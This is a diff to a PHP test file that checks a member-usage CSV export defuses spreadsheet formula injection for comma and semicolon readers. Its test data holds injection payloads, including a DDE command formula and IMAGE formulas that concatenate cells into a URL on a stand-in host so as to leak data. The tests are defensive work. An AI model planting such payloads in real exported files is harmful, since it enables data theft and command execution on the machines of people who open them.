@@ -74,6 +74,44 @@ it('neutralizes a formula in an exported member name', function (): void {
         ->and($csv)->not->toContain("\n=cmd|calc!A1");
 });
 
+it('keeps every exported member name inside one text cell for comma and semicolon readers', function (string $name): void {
+    $organization = OrganizationTestSupport::organization();
+    OrganizationTestSupport::licence($organization, 3);
+    app(SeatService::class)->activate(OrganizationTestSupport::member($organization, User::factory()->create(['name' => $name])));
+
+    $lines = array_values(array_filter(explode("\n", substr(app(OrganizationUsageService::class)->csv($organization, 'en'), 3))));
+    $columns = count(str_getcsv($lines[0], ',', '"', ''));
+
+    expect($columns)->toBeGreaterThan(4);
+
+    foreach ($lines as $line) {
+        expect(str_getcsv($line, ',', '"', ''))->toHaveCount($columns);
+
+        foreach ([',', ';'] as $separator) {
+            foreach (str_getcsv($line, $separator, '"', '') as $cell) {
+                expect((string) $cell)->not->toMatch('/^\s*[=+\-@]/');
+            }
+        }
+    }
+})->with([
+    'semicolons in the name' => ['A;=IMAGE(C3&A2);https://example.test/?x=;'],
+    'a backslash before a quote' => ['A\\",=IMAGE(C3&B2),https://example.test/?x=,\\"'],
+    'spaces after a separator' => ['A\\",  +1,\\"'],
+]);
+
+it('exports an ordinary member name unchanged', function (string $name): void {
+    $organization = OrganizationTestSupport::organization();
+    OrganizationTestSupport::licence($organization, 3);
+    app(SeatService::class)->activate(OrganizationTestSupport::member($organization, User::factory()->create(['name' => $name])));
+
+    $names = array_map(
+        static fn (string $line): string => (string) str_getcsv($line, ',', '"', '')[0],
+        explode("\n", app(OrganizationUsageService::class)->csv($organization, 'en')),
+    );
+
+    expect($names)->toContain($name);
+})->with(["O'g'il", 'Ali-Vali', 'A-1 =B', 'Karimov, Ali']);
+
 /**
  * QA-03: an ownership transfer leaves the previous owner `admin` with no seat. The row
  * action gated on `consumesSeat()` was hidden for exactly that state, so the panel had no
